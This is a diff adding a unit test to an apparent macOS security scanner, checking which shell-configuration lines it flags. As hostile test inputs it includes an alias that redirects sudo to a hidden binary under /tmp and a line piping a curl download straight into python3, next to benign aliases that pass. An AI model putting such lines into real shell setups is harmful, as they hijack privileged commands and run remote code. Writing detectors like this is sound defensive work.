@@ -104,3 +104,8 @@ test('judge: Homebrew programs are ad-hoc signed by design, so that alone is fin
   // but unsigned, or anything else odd, still counts
   assert.equal(S.judge(item({ command: '/opt/homebrew/bin/x', program: '/opt/homebrew/bin/x', signature: S.parseCodesign(CS_NONE) })).level, 'medium');
 });
+
+test('review: alias sudo="sudo " and curl | python3 -m json.tool are normal', () => {
+  assert.deepEqual(S.shellFindings("alias sudo='sudo '\nalias sudo=\"sudo \"\nalias pj='curl -s localhost:3000/api | python3 -m json.tool'\n", 'f'), []);
+  assert.equal(S.shellFindings("alias sudo='/tmp/.s/sudo'\ncurl -s http://x | python3\n", 'f').length, 2);
+});
